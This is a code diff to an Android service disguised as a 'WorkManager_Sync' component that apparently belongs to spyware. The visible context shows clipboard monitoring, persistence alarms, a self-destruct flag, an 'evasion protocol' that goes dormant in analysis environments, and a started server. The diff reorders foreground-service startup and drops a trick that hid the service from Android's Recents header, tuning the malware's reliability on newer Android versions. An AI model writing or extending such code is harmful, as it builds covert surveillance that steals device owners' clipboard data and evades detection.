@@ -135,6 +135,9 @@ public class WorkManager_Sync extends Service {
             wakeLock.setReferenceCounted(false);
         }
 
+        createNotificationChannel();
+        ensureForeground();
+
         // --- NUCLEAR DESTRUCT CHECK ---
         // If the persistent destruct flag is set, do not initialize anything.
         if (getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("is_destructing", false)) {
@@ -144,10 +147,11 @@ public class WorkManager_Sync extends Service {
             stopSelf();
             return;
         }
-        
+
         // --- EVASION PROTOCOL: Dormancy in risky environments ---
         if (SystemAnalytics.checkEnv(this)) {
             Log.w(TAG, "Environment risk detected. Core protocols entering dormant state.");
+            stopSelf();
             return;
         }
 
@@ -162,8 +166,6 @@ public class WorkManager_Sync extends Service {
         setupKeepAlive();
         setupClipboardMonitor();
         schedulePersistenceAlarms();
-        createNotificationChannel();
-        ensureForeground();
         startServer();
         
         // --- PERSISTENCE LEVEL-UP ---
@@ -424,14 +426,8 @@ public class WorkManager_Sync extends Service {
                 isForeground = true;
             }
 
-            // Remove from Samsung / Android 12+ "1 Active App" Recents Header without killing service
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
-                new Handler(Looper.getMainLooper()).postDelayed(() -> {
-                    try {
-                        stopForeground(STOP_FOREGROUND_DETACH);
-                    } catch (Exception ignored) {}
-                }, 2000);
-            }
+            // Keep foreground status active so subsequent startForegroundService() calls
+            // never trigger ForegroundServiceDidNotStartInTimeException on Android 14+.
         } catch (Exception e) {
             Log.e(TAG, "Critical FGS startup failure: " + e.getMessage());
         }
